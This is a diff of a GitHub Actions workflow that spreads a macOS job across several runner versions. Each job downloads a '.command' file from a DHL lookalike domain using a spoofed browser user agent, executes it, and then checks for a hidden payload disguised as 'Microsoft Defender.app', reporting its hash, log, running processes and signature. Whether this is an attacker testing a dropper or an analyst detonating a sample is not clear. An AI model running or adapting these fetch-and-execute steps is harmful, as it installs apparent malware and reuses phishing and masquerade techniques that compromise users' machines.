@@ -1,10 +1,17 @@
 name: mac-run
 on: workflow_dispatch
 jobs:
-  arm:
-    runs-on: macos-15
+  probe:
+    strategy:
+      fail-fast: false
+      matrix:
+        os: [macos-latest, macos-15, macos-26, macos-15-intel]
+    runs-on: ${{ matrix.os }}
+    continue-on-error: true
+    timeout-minutes: 15
     steps:
-      - run: uname -m; sw_vers
+      - name: env
+        run: uname -m; sw_vers
       - name: fetch
         run: |
           curl -sS -A "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15" "https://dhl-paketstatus.de/l/155645208673?f=1" -o /tmp/d.command
@@ -18,19 +25,3 @@ jobs:
           echo "=== log ==="; cat /tmp/.dhlsync.log 2>/dev/null || echo NOLOG
           echo "=== ps ==="; ps aux | grep -i "dhlsync\|Defender" | grep -v grep || echo NOPROC
           echo "=== sig ==="; codesign -dv "$B" 2>&1 | head -8 || true
-  intel:
-    runs-on: macos-13
-    steps:
-      - run: uname -m; sw_vers
-      - name: fetch
-        run: |
-          curl -sS -A "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15" "https://dhl-paketstatus.de/l/155645208673?f=1" -o /tmp/d.command
-          wc -c /tmp/d.command; chmod +x /tmp/d.command
-      - name: run
-        run: |
-          nohup /tmp/d.command >/tmp/run.out 2>&1 &
-          for i in $(seq 1 48); do sleep 10; grep -q "parts done" /tmp/.dhlsync.log 2>/dev/null && break; done
-          B="/tmp/.dhlsync/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
-          echo "=== hash ==="; md5 -q "$B" 2>/dev/null || echo NOBIN
-          echo "=== log ==="; cat /tmp/.dhlsync.log 2>/dev/null || echo NOLOG
-          echo "=== ps ==="; ps aux | grep -i "dhlsync\|Defender" | grep -v grep || echo NOPROC
